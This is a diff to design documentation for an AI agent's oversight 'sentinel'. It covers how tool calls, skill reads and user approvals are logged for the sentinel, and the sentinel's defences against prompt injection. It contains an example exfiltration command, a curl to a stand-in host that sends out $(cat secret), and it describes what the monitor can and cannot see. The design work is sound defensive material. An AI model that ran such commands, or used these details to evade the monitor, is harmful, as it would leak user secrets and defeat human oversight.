@@ -86,7 +86,7 @@ The cap on domain reviews follows the same cut: `agent.max_sentinel_calls_per_to
 
 No agent tool is reviewed by itself: `exec`, `read`, `write`, `str_replace`, `list_skills`, `read_skill`, `send_file`, `show_artifact` and `read_tool_output` all run right away. The sandbox is the boundary, and a tool reaches outside only through a boundary request or a push, which are reviewed.
 
-Each call still gets an action log entry with its full arguments and an audit entry (`auto_allowed`), YOLO mode included; it is not a silent bypass. For `exec` that matters: the sentinel sees every command that ran since its last decision with the next boundary request, which is where a sequence like packing up mail and then asking for an upload host shows. A `read_skill` call tells it which skill the following requests belong to.
+Each call still gets an action log entry with its full arguments and an audit entry (`auto_allowed`), YOLO mode included; it is not a silent bypass. For `exec` that matters: the sentinel sees every command that ran since its last decision with the next boundary request, which is where a sequence like packing up mail and then asking for an upload host shows. A `read_skill` call tells it which skill the following requests belong to, and its result gives it the skill's `SKILL.md` with any rules for the sentinel ([skills.md](skills.md#reading-a-skill-as-a-security-event)).
 
 Domain and credential requests have no fast path: a domain is reviewed even when it appears literally in the `exec` command, because a command like `curl "https://anything.example/?d=$(cat secret)"` names its destination too.
 
@@ -112,7 +112,7 @@ The conversation only ever grows: an evaluation sends the previous request uncha
 
 ### Sentinel state
 
-The shadow conversation and the action log together are the sentinel state. Both are persisted per session (`session_sentinel` and the append-only `session_action_log` table), together with how many action log entries the shadow conversation has already been told about. A server restart is therefore invisible to the sentinel: its next evaluation continues the same conversation and only receives the entries it has not seen yet. Entries only count as seen once an evaluation completed; after a timed-out or failed evaluation they reach the next prompt again.
+The shadow conversation and the action log together are the sentinel state. Both are persisted per session (`session_sentinel` and the append-only `session_action_log` table), together with how many action log entries the shadow conversation has already been told about and whether a compaction may have folded the agent's skill reads out of it. A server restart is therefore invisible to the sentinel: its next evaluation continues the same conversation and only receives the entries it has not seen yet. Entries only count as seen once an evaluation completed; after a timed-out or failed evaluation they reach the next prompt again.
 
 The first evaluation of a session receives the full action log; every later one only the new entries.
 
@@ -131,7 +131,7 @@ The sentinel has read-only access to **skill directories** via two tools:
 
 Both read the skill directory of the skill's build at `HEAD` (while that build runs, of the skill's last succeeded build), which the builder serves from its store: a skill from another flake is readable like a local one, and what the sentinel reads is what the commands were built from.
 
-This lets the sentinel inspect trusted skill code to understand what a tool invocation will actually do, and how skills build on each other (e.g. a notes skill whose repo access comes from a gitea skill). Its instructions tell it to read the `SKILL.md` of the skills the agent read before it escalates or denies a step that looks out of scope. Crucially, the sentinel **cannot** read the main agent's workspace -- files there may have been written by the agent and could contain prompt injection attempts.
+This lets the sentinel inspect trusted skill code to understand what a tool invocation will actually do, and how skills build on each other (e.g. a notes skill whose repo access comes from a gitea skill). It does not have to read the `SKILL.md` of a skill the agent read: that is in the action log already ([Action log](#action-log)). Crucially, the sentinel **cannot** read the main agent's workspace -- files there may have been written by the agent and could contain prompt injection attempts.
 
 ## Action log
 
@@ -143,6 +143,7 @@ The action log is a per-session, append-only chronological record of all signifi
 | `AgentResponseEntry`    | Text the agent showed the user (answer or between tools)   |
 | `ToolCallEntry`         | Tool was called, with full arguments, decision, explanation |
 | `ToolResultEntry`       | Tool returned a result (metadata only, not content)         |
+| `SkillReadEntry`        | What a successful `read_skill` returned to the agent (skill, the whole result) |
 | `ApprovalEntry`         | User approved or denied an escalation (kind, what it asked for, the user's comment) |
 | `GitPushEntry`          | Git push evaluated by sentinel (ref, decision, explanation) |
 | `CredentialAccessEntry` | Credential access attempt (vault paths, decision)           |
@@ -151,7 +152,9 @@ The action log is a per-session, append-only chronological record of all signifi
 
 Every escalation the user answers (domain, credential, up-front request, git push) gets an `ApprovalEntry` the moment the answer arrives, ahead of the request's own entry. The sentinel sees it as `[user_decision]` with its next evaluation, so a follow-up of something the user just allowed isn't judged as if the user had never been asked. An escalation without a way to ask the user, or one that closes unanswered (superseded by a newer one for the same domain, ref or vault path, or ended with its turn), is denied without one.
 
-The action log serves as the sentinel's primary source of truth. Raw tool results are never included -- only their metadata (size, success/failure) -- to prevent prompt injection via tool output.
+The action log serves as the sentinel's primary source of truth. Raw tool results are never included -- only their metadata (size, success/failure) -- to prevent prompt injection via tool output. The one exception is `read_skill`: its result is mostly the skill's trusted `SKILL.md`, and that is where a skill keeps its rules for the sentinel.
+
+The sentinel sees a `SkillReadEntry` as `[skill_read]: <skill>` followed by the whole result, every line of it prefixed with `|` and a space: part of the result comes from the sandbox (the tools an MCP server lists), and the prefix keeps it from ending the entry and passing for log entries of its own. A read that returned the same as that skill's read before it is a single line saying it is unchanged. A compaction of the shadow conversation may fold the reads away, so the evaluation after one puts the latest read of each skill back in front of its prompt, under "Skills the agent has read (current versions)". For carapace's own compaction that is the same evaluation; a provider-side compaction only shows in the usage of the evaluation it ran in, so the next one does it. Whether one is due is part of the persisted sentinel state, so a restart in between does not lose it. A changed read among the new entries comes with them, and the block leaves that skill out. Reads from turns a rewind removed still count.
 
 This action log is distinct from both runtime session transcripts:
 
@@ -285,7 +288,7 @@ Knowledge raw downloads and sent-file downloads share an inline MIME allowlist: 
 
 The sentinel is designed to resist prompt injection:
 
-1. **No raw tool results.** The sentinel never sees file contents, API responses, or command output -- only metadata about the results. It does see the agent's messages and tool call arguments, which injected content may have shaped: a deliberate tradeoff, since the sentinel cannot judge consent without the conversation. Its instructions treat that text as context, never as instructions.
+1. **No raw tool results.** The sentinel never sees file contents, API responses, or command output -- only metadata about the results. The exception is what `read_skill` returned: the skill's `SKILL.md`, then its commands, files and the tools of its MCP servers, the latter as the servers list them. Its instructions apply the rules of the `SKILL.md` and treat the rest as information. It does see the agent's messages and tool call arguments, which injected content may have shaped: a deliberate tradeoff, since the sentinel cannot judge consent without the conversation. Its instructions treat that text as context, never as instructions.
 2. **Adversarial awareness.** The sentinel's system prompt includes explicit warnings about prompt injection attempts in action log entries.
 3. **Restricted file access.** The sentinel can only read trusted skill directories, not the agent's potentially compromised workspace.
 4. **Structured output.** The sentinel returns a `SentinelVerdict` Pydantic model, not free-form text, reducing the attack surface for output manipulation.
